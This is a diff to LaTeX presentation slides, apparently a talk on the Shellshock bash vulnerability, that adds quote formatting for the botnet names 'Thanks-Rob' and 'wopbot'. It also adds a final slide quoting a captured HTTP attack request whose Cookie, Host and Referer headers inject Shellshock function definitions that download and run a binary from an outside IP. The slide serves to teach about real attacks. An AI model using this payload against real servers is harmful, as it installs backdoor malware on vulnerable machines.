@@ -233,12 +233,12 @@ Scanning, Reverse shell, DDos
 \end{center}
 \pause
 \ \\
-Botnet "Thanks-Rob":
+Botnet ``Thanks-Rob'':
 \begin{itemize}
 \item Repurposing of a PoC by Robert Graham to install backdoor malware.
 \end{itemize}
 \pause
-Botnet "wopbot":
+Botnet ``wopbot'':
 \begin{itemize}
 \item DDos against Akamai
 \item Port scanning against the US DoD
@@ -255,6 +255,20 @@ As of 2014-09-30: \\
 \begin{frame}[allowframebreaks]
 \frametitle{References}
 \printbibliography
+\end{frame}
+
+\begin{frame}[fragile,plain,noframenumbering]
+\begin{minted}{http}
+GET / HTTP/1.0
+ User-Agent: Thanks-Rob
+ Cookie:() { :; }; wget -O /tmp/besh \
+ http://162.253.66.76/nginx; chmod 777 /tmp/besh; /tmp/besh;
+ Host:() { :; }; wget -O /tmp/besh \
+ http://162.253.66.76/nginx; chmod 777 /tmp/besh; /tmp/besh;
+ Referer:() { :; }; wget -O /tmp/besh \
+ http://162.253.66.76/nginx; chmod 777 /tmp/besh; /tmp/besh;
+ Accept: */*
+\end{minted}
 \end{frame}
 
 \end{document}
